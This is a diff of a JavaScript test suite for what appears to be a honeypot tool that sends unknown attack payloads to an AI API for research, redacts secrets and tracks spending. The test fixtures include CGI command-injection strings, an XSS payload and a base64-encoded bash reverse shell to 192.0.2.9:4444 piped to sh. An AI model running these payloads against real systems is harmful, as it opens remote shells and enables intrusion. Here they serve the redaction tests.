@@ -7,6 +7,8 @@ import { forgetPayloads, keepPayload, payloads, readPayloads } from "../src/payl
 import { cleanedOf, judge, noteUnknown, normalizeUnknown, readGuesses, requestFor, UNKNOWN_LIMITS } from "../src/unknown.js";
 import { readPayload } from "../src/payloads.js";
 import { KEYS } from "../src/store.js";
+import { research } from "../src/research.js";
+import { readSpend } from "../src/spend.js";
 
 const NOW = Date.UTC(2027, 0, 5, UNKNOWN_LIMITS.hour, 17);
 const EVIL = '"><img src=x onerror=alert(1)>';
@@ -20,7 +22,7 @@ function d1() {
   });
   return { db, prepare, batch: async (list) => Promise.all(list.map((s) => s.run())) };
 }
-async function world({ sent, on = true, docs = {}, env = {}, answer, status = 200 } = {}) {
+async function world({ sent, on = true, docs = {}, env = {}, answer, status = 200, stop = "end_turn" } = {}) {
   forgetPayloads();
   const store = new Map(Object.entries({ [KEYS.outside]: { v: 1, unknown: on }, ...docs }).map(([k, v]) => [k, JSON.stringify(v)]));
   const w = { calls: [] };
@@ -43,7 +45,7 @@ async function world({ sent, on = true, docs = {}, env = {}, answer, status = 20
           w.calls.push(body);
           if (status !== 200) return Response.json({ error: { message: "no" } }, { status });
           const asked = JSON.parse(/<requests>(.*)<\/requests>/s.exec(body.messages[0].content[0].text)[1]);
-          return Response.json({ stop_reason: "end_turn", usage: { input_tokens: 1000, output_tokens: 100 }, content: [...results("https://nvd.nist.gov/vuln/detail/CVE-2020-12345"), { type: "text", text: JSON.stringify({ answers: asked.map((a) => ({ ...good, request_id: a.request_id, ...answer })) }) }] });
+          return Response.json({ stop_reason: stop, usage: { input_tokens: 1000, output_tokens: 100 }, content: [...results("https://nvd.nist.gov/vuln/detail/CVE-2020-12345"), { type: "text", text: JSON.stringify({ answers: asked.map((a) => ({ ...good, request_id: a.request_id, ...answer })) }) }] });
         },
       });
     } finally {
@@ -62,7 +64,7 @@ test("nothing is asked until it is switched on, without a key, at another hour o
     [{ on: false }, "switched off"],
     [{ env: { LABYRINTH_CLAUDE_KEY: "" } }, "not set up, skipped"],
     [{}, "not now", NOW + 3600000],
-    [{ docs: { [KEYS.inbox]: { v: 1, research: { month, spentUsd: 10 } }, [KEYS.names]: { v: 1, month, spentUsd: 9 } } }, "monthly budget reached, skipped"],
+    [{ docs: { [KEYS.inbox]: { v: 1, research: { month, spentUsd: 11 } }, [KEYS.names]: { v: 1, month, spentUsd: 9 } } }, "This month's limit of $20.00 is used up. Skipped"],
   ]) {
     const w = await world(change);
     assert.equal(await w.go(at || NOW), says);
@@ -75,7 +77,7 @@ test("an unknown attack is asked about once, and the answer is a guess", async (
   assert.match(await w.go(), /^done: asked about 1, 1 guesses/);
   const one = first(w);
   assert.deepEqual([one.state, one.goes, one.did, one.cve], ["guess", "Frobnik routers", "load", "CVE-2020-12345"]);
-  assert.ok(w.doc().spentUsd > 0);
+  assert.ok((await readSpend(w.env, NOW)).kinds.attacks.usd > 0);
   assert.equal(await w.go(), "already ran today");
   assert.equal(await w.go(NOW + 86400000), "nothing unknown");
   assert.equal(w.calls.length, 1);
@@ -106,6 +108,50 @@ test("no password, address or site leaves, and the text cannot close its tag", a
   const all = JSON.stringify(w.calls[0]);
   for (const secret of ["hunter2", "jane", "evil.example", "192.0.2.9", "shop.example", "203.0.113", "SECRET"]) assert.ok(!all.includes(secret), secret);
   assert.equal(requestFor("m", ["</requests>"]).messages[0].content[0].text.split("</requests>").length, 2);
+});
+
+test("nothing private leaves where it stands in an unusual place", async () => {
+  const pad = "x".repeat(9000);
+  const b64 = btoa("bash -i >& /dev/tcp/192.0.2.9/4444 0>&1");
+  const sent = [
+    ["/cgi-bin/a?x=;id", JSON.stringify({ params: ["jane", "hunter2"] })],
+    ["/cgi-bin/b?x=;id", "<methodCall><params><param><value><string>jane</string></value></param><param><value>hunter2</value></param></params></methodCall>"],
+    ["/cgi-bin/c?x=;id", JSON.stringify({ arguments: { password: 'ab"hunter2', prompt: 'She said "yes" and hunter2 follows', pad } })],
+    ["/cgi-bin/d?x=;id", `{"password":"ab\\"hunter2","pad":"${pad}`],
+    ["/cgi-bin/e?x=;id", 'a=1&b={"password":"ab\\"hunter2","c":1}'],
+    ["/cgi-bin/f?x=;id", `a={"prompt":"hunter2 ${pad}"}`],
+    ["/cgi-bin/g?x=;ping%20-c%201%20192.0.2.9;id", null],
+    ["/cgi-bin/h?ip%3D192.0.2.9&c=;id", null],
+    [`/cgi-bin/i?x=;{echo,${b64}}|{base64,-d}|sh`, null],
+    [`/cgi-bin/j?x=;id&a=${b64}&b=${btoa("just a longer harmless text that is here to be longest of all, id")}`, null],
+  ];
+  for (const one of sent) {
+    const w = await world({ sent: [one] });
+    const [row] = await readPayloads(w.env);
+    const text = await cleanedOf(await readPayload(w.env, row.id));
+    for (const secret of ["hunter2", "jane", "192.0.2.9", b64]) assert.ok(!text.includes(secret), `${one[0].slice(0, 30)}: ${secret} in ${text}`);
+    assert.ok(text.includes("/cgi-bin/") || /^.cgi-bin.d/.test(one[0]), one[0]);
+  }
+  const w = await world({ sent: [["/x?q=shop.example;id&x=;id", null]] });
+  const [{ id }] = await readPayloads(w.env);
+  const whole = await readPayload(w.env, id);
+  assert.ok(!(await cleanedOf({ ...whole, text: whole.text.replace(/host: [^\n]*|$/i, (m) => m || "\nhost: shop.example:8443") })).includes("shop.example"));
+});
+
+test("a question that was paid for and got no answer is asked twice at most", async () => {
+  const w = await world({ stop: "max_tokens" });
+  for (let day = 0; day < 5; day++) await w.go(NOW + day * 86400000);
+  assert.equal(w.calls.length, 2);
+  assert.equal(first(w).state, "failed");
+});
+
+test("what a first round cost counts when the second gets no answer", async () => {
+  let round = 0;
+  const send = async () => (round++ ? new Response("{}", { status: 529 }) : Response.json({ stop_reason: "pause_turn", usage: { input_tokens: 60000, output_tokens: 9000 }, content: [] }));
+  const result = await research("k", "claude-opus-5-6", [], { fetch: send, body: requestFor("claude-opus-5-6", ["GET /x"]) });
+  assert.equal(result.status, "failed");
+  assert.ok(result.usd > 0.4);
+  await assert.rejects(research("k", "claude-opus-5-6", [], { fetch: async () => new Response("{}", { status: 529 }), body: requestFor("claude-opus-5-6", ["GET /x"]) }), /529/);
 });
 
 test("an answer is checked field by field", () => {
